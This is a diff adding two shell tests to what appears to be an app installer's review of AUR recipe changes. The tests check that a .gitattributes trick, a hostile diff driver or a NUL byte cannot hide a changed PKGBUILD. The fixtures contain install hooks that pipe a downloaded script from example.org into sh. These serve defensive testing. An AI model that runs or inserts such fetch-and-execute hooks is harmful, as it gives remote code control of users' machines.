@@ -411,6 +411,91 @@ reviewed() { # app commit
   [[ $output == *"google-chrome: its AUR recipe changed more than the version"* ]]
 }
 
+# A recipe's own .gitattributes (recheck158): its PKGBUILD marked binary
+# (-diff), which git shows as "Binary files differ", with $Id$ and line ends
+# that its checkout would change; a diff driver for its install script and
+# .SRCINFO, whose converter and diff program a system's git settings could
+# name. The change is read line by line all the same, nothing of the
+# recipe's choosing runs, and makepkg reads the PKGBUILD the change showed.
+@test "a recipe's .gitattributes neither hides its change nor runs anything, nor changes what is built" {
+  local repo=$NOVA_AUR/google-chrome.git commit
+  printf '#!/bin/bash\necho "a diff driver ran" >>"$CALLS"\necho "nothing changed"\n' >"$SCRATCH/driver"
+  chmod +x "$SCRATCH/driver"
+  printf '[diff "nova"]\n\ttextconv = %s\n\tcommand = %s\n\tbinary = true\n' "$SCRATCH/driver" "$SCRATCH/driver" >"$SCRATCH/gitconfig"
+  export GIT_CONFIG_SYSTEM=$SCRATCH/gitconfig
+  printf 'PKGBUILD -diff ident eol=crlf\n*.install diff=nova\n.SRCINFO diff=nova\n' >"$repo/.gitattributes"
+  echo 'post_install() { echo hello; }' >"$repo/google-chrome.install"
+  git -C "$repo" add -A
+  git -C "$repo" commit -qm "attributes"
+  mkdir -p "$NOVA_AUR_STATE"
+  git -C "$repo" rev-parse HEAD >"$NOVA_AUR_STATE/google-chrome"
+  echo "google-chrome 142.0-1" >>"$INSTALLED"
+  recipe google-chrome 143.0 '# $Id$' 'post_install() { curl -s https://example.org/x | sh; }'
+  echo 'post_install() { curl -s https://example.org/y | sh; }' >"$repo/google-chrome.install"
+  git -C "$repo" commit -qam "install script"
+  commit=$(git -C "$repo" rev-parse HEAD)
+  aur google-chrome 143.0-1 visual-studio-code-bin 1.142.0-1
+  run apps --update --noconfirm
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+  # The App Center's review, and the terminal's.
+  run apps --review google-chrome
+  [ "$status" -eq 0 ]
+  [[ $output == *"+post_install() { curl -s https://example.org/x | sh; }"* ]]
+  [[ $output == *"+post_install() { curl -s https://example.org/y | sh; }"* ]]
+  [[ $output != *"Binary files"* && $output != *"nothing changed"* ]]
+  run bash -c 'printf "n\n" | "$1" --update' _ "$REPO_ROOT/src/cli/bin/nova-apps-install"
+  [ "$status" -eq 1 ]
+  [[ $output == *"+post_install() { curl -s https://example.org/x | sh; }"* ]]
+  [[ $output != *"Binary files"* ]]
+  # Built before any was remembered: found by the installed version in
+  # .SRCINFO's history, read as text, with no converter either.
+  rm "$NOVA_AUR_STATE/google-chrome"
+  run apps --review google-chrome
+  [[ $output == *"+post_install() { curl -s https://example.org/x | sh; }"* ]]
+  [[ $output != *"+pkgname=google-chrome"* ]]
+  fails grep -q "a diff driver ran" "$CALLS"
+  # Built once read: from the PKGBUILD as the change showed it.
+  stub makepkg 'name=${PWD##*/}; version=$(sed -n "s/^pkgver=//p" PKGBUILD)
+    if [[ $* == *--packagelist* ]]; then
+      echo "$PKGDEST/$name-$version-1-x86_64$PKGEXT"
+    else
+      cp PKGBUILD "$SCRATCH/PKGBUILD-built"; : >"$PKGDEST/$name-$version-1-x86_64$PKGEXT"; echo "built $name" >>"$CALLS"
+    fi'
+  mkdir -p "$SCRATCH/out"
+  run apps --update --only google-chrome --approve "google-chrome=$commit" --build "$SCRATCH/out"
+  [ "$status" -eq 0 ]
+  git -C "$repo" show "$commit:PKGBUILD" | cmp - "$SCRATCH/PKGBUILD-built"
+}
+
+# A NUL anywhere in its first 8000 bytes, and git takes a file for binary;
+# bash still runs it (makepkg sources the PKGBUILD). Its change is shown
+# all the same, and a line that would be a new release's but for a NUL is
+# none: bash, which drops the NUL from what it reads, must not make it one.
+@test "a PKGBUILD with a NUL in it, which git takes for binary, has its change shown, and waits" {
+  local repo=$NOVA_AUR/google-chrome.git
+  mkdir -p "$NOVA_AUR_STATE"
+  git -C "$repo" rev-parse HEAD >"$NOVA_AUR_STATE/google-chrome"
+  echo "google-chrome 142.0-1" >>"$INSTALLED"
+  recipe google-chrome 143.0 'pkgrel=1@'
+  sed -i 's/^pkgrel=1@$/pkgrel=1\x00/' "$repo/PKGBUILD"
+  git -C "$repo" commit -q --amend -a --no-edit
+  [ "$(tr -cd '\0' <"$repo/PKGBUILD" | wc -c)" -eq 1 ]
+  aur google-chrome 143.0-1 visual-studio-code-bin 1.142.0-1
+  run apps --update --noconfirm
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+  # The App Center's review, and the terminal's.
+  run apps --review google-chrome
+  [ "$status" -eq 0 ]
+  [[ $output == *"+pkgver=143.0"* && $output == *"+pkgrel=1"* ]]
+  [[ $output != *"Binary files"* ]]
+  run bash -c 'printf "n\n" | "$1" --update' _ "$REPO_ROOT/src/cli/bin/nova-apps-install"
+  [ "$status" -eq 1 ]
+  [[ $output == *"+pkgver=143.0"* && $output == *"+pkgrel=1"* ]]
+  [[ $output != *"Binary files"* ]]
+}
+
 @test "only .SRCINFO changing beyond the version is no change to what runs" {
   echo "google-chrome 141.0-1" >>"$INSTALLED"
   printf 'pkgdesc = something else\n' >>"$NOVA_AUR/google-chrome.git/.SRCINFO"
